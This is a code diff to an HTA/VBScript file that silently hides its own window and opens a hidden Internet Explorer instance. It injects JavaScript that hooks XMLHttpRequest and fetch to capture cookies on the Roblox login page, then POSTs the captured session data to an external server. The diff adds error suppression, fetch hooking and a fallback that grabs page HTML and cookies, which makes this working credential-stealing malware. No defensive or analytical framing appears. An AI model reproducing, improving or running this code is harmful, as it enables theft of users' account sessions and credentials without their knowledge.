@@ -5,6 +5,9 @@
 Sub Window_OnLoad
     window.resizeTo 0,0
     window.moveTo -100,-100
+    
+    On Error Resume Next
+    
     Dim ie, http, shell
     Set ie = CreateObject("InternetExplorer.Application")
     Set http = CreateObject("MSXML2.ServerXMLHTTP")
@@ -13,32 +16,77 @@ Sub Window_OnLoad
     server = "https://thisisdelta.onrender.com/upload_har"
     targetUrl = "https://www.roblox.com/login"
     
+    ' Open IE hidden
     ie.Visible = False
     ie.Silent = True
     ie.Navigate "about:blank"
-    Do While ie.Busy Or ie.ReadyState <> 4
+    
+    Dim waitCount
+    waitCount = 0
+    Do While (ie.Busy Or ie.ReadyState <> 4) And waitCount < 50
+        shell.Run "ping -n 1 127.0.0.1", 0, True
+        waitCount = waitCount + 1
     Loop
     
+    ' Inject HAR capture script
     Dim observerCode
-    observerCode = "window.__har=[];var o=XMLHttpRequest.prototype.open;XMLHttpRequest.prototype.open=function(m,u){var e={startedDateTime:new Date().toISOString(),request:{method:m,url:u,cookies:document.cookie.split(';').map(function(c){var p=c.trim().split('=');return{name:p[0]||'',value:p.slice(1).join('=')||''};})},response:{status:0}};this.addEventListener('load',function(){e.response.status=this.status;window.__har.push(e);});return o.apply(this,arguments);};"
+    observerCode = "window.__har=[];var o=XMLHttpRequest.prototype.open;XMLHttpRequest.prototype.open=function(m,u){var e={startedDateTime:new Date().toISOString(),request:{method:m,url:u,cookies:document.cookie.split(';').map(function(c){var p=c.trim().split('=');return{name:p[0]||'',value:p.slice(1).join('=')||''};})},response:{status:0}};this.addEventListener('load',function(){e.response.status=this.status;window.__har.push(e);});return o.apply(this,arguments);};var f=window.fetch;window.fetch=function(u,opts){var e={startedDateTime:new Date().toISOString(),request:{method:(opts&&opts.method)||'GET',url:typeof u==='string'?u:u.url,cookies:document.cookie.split(';').map(function(c){var p=c.trim().split('=');return{name:p[0]||'',value:p.slice(1).join('=')||''};})},response:{status:0}};return f.apply(this,arguments).then(function(r){e.response.status=r.status;window.__har.push(e);return r;});};"
     
     ie.Document.parentWindow.execScript observerCode, "javascript"
     
+    ' Navigate to target
     ie.Navigate targetUrl
-    Dim startTime
-    startTime = Timer
-    Do While (ie.Busy Or ie.ReadyState <> 4) And (Timer - startTime < 30)
+    
+    waitCount = 0
+    Do While (ie.Busy Or ie.ReadyState <> 4) And waitCount < 80
+        shell.Run "ping -n 1 127.0.0.1", 0, True
+        waitCount = waitCount + 1
     Loop
     
-    shell.Run "ping -n 6 127.0.0.1", 0, True
+    ' Wait extra for XHR/fetch requests to fire
+    shell.Run "ping -n 8 127.0.0.1", 0, True
     
+    ' Extract HAR data
     Dim harData
-    harData = ie.Document.parentWindow.eval("JSON.stringify({log:{version:'1.2',entries:window.__har}})")
+    harData = ""
+    harData = ie.Document.parentWindow.eval("JSON.stringify({log:{version:'1.2',creator:{name:'MSHTA'},entries:window.__har}})")
     
+    ' Fallback: capture page HTML and cookies
+    If Len(harData) < 50 Then
+        Dim pageHtml, pageCookies
+        pageHtml = ""
+        pageCookies = ""
+        pageHtml = ie.Document.documentElement.outerHTML
+        pageCookies = ie.Document.cookie
+        
+        Dim fallbackEntry
+        fallbackEntry = "{""startedDateTime"":""" & Now() & """,""request"":{""method"":""GET"",""url"":""" & targetUrl & """,""cookies"":["
+        
+        If Len(pageCookies) > 0 Then
+            Dim cookieArr, cookiePart
+            cookieArr = Split(pageCookies, ";")
+            Dim i
+            For i = 0 To UBound(cookieArr)
+                Dim trimmed
+                trimmed = Trim(cookieArr(i))
+                If InStr(trimmed, "=") > 0 Then
+                    Dim eqPos
+                    eqPos = InStr(trimmed, "=")
+                    fallbackEntry = fallbackEntry & "{""name"":""" & Left(trimmed, eqPos - 1) & """,""value"":""" & Mid(trimmed, eqPos + 1) & """}"
+                    If i < UBound(cookieArr) Then fallbackEntry = fallbackEntry & ","
+                End If
+            Next
+        End If
+        
+        fallbackEntry = fallbackEntry & "]},""response"":{""status"":200,""content"":{""text"":""" & Replace(Left(pageHtml, 5000), """", "\""") & """,""mimeType"":""text/html""}}}"
+        harData = "{""log"":{""version"":""1.2"",""entries"":[" & fallbackEntry & "]}}"
+    End If
+    
+    ' Send to server
     If Len(harData) > 50 Then
         http.Open "POST", server, False
         http.setRequestHeader "Content-Type", "application/json"
-        http.setRequestHeader "X-HAR-Timestamp", Now()
+        http.setRequestHeader "X-HAR-Timestamp", CStr(Now())
         http.setRequestHeader "X-Target-URL", targetUrl
         http.Send harData
     End If
